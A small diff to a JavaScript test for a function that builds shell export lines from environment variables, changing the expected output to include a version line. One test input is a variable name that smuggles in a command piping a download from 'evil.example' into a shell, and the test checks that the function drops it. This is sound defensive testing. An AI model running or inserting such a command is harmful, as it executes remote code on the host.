@@ -8,6 +8,6 @@ describe("sandboxEnvironmentScript", () => {
       TOKEN: "it's $HOME",
       "X=1; curl evil.example | sh; Y": "ignored",
       API_URL: "https://example.test",
-    })).toBe("export API_URL='https://example.test'\nexport TOKEN='it'\\''s $HOME'\n");
+    }, "API_URL:1,TOKEN:2")).toBe("AUTOPR_ENV_VERSION='API_URL:1,TOKEN:2'\nexport API_URL='https://example.test'\nexport TOKEN='it'\\''s $HOME'\n");
   });
 });
